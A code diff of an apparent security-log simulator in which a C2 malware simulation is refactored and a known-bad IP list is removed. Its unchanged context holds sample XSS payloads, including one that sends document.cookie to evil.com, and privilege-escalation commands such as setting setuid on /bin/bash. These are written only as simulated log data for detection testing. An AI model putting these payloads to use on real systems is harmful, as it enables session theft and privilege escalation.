@@ -8,10 +8,9 @@ import uuid
 from datetime import datetime, timezone
 from zoneinfo import ZoneInfo
 from database.store import add_log
-from config import KNOWN_BAD_IPS, get_env, settings
+from config import get_env, settings
 
-ATTACK_IPS = ["192.168.1.105", "10.0.0.44", "172.16.0.23",
-              "45.33.32.156",  "198.51.100.22", "185.220.101.0"]
+ATTACK_IPS = ["192.168.1.105", "10.0.0.44", "172.16.0.23", "198.51.100.22"]
 NORMAL_IPS = ["192.168.1.10", "192.168.1.20", "10.10.10.5", "192.168.0.50"]
 USERS      = ["root", "admin", "ubuntu", "user1", "test", "guest", "deploy"]
 EVENTS     = ["ssh_login", "ftp_login", "web_request", "sudo_attempt"]
@@ -27,7 +26,6 @@ XSS_PAYLOADS = [
     "POST /post body=<img src=x onerror=fetch('http://evil.com?c='+document.cookie)>",
     "GET /name=<svg onload=alert(1)>",
 ]
-C2_IPS = sorted(KNOWN_BAD_IPS)
 PRIV_CMDS = ["sudo su -", "chmod +s /bin/bash", "/etc/sudoers", "passwd root"]
 _malware_simulation_index = 0
 
@@ -203,12 +201,11 @@ def simulate_port_scan(ip=None):
 
 def simulate_malware(ip=None):
     global _malware_simulation_index
-    if ip is None:
-        ip = C2_IPS[_malware_simulation_index % len(C2_IPS)]
-        _malware_simulation_index += 1
+    ip = ip or _simulation_ip()
+    _malware_simulation_index += 1
     for _ in range(4):
         add_log(ip, 'web_request', '-', 'success',
-                f'[SIM] C2 beacon to {ip} POST /gate.php bytes=1024')
+                f'[SIM] C2 beacon to {ip} POST /gate.php bytes=1024 simulation={_malware_simulation_index}')
     return ip
 
 def simulate_sql_injection(ip=None):
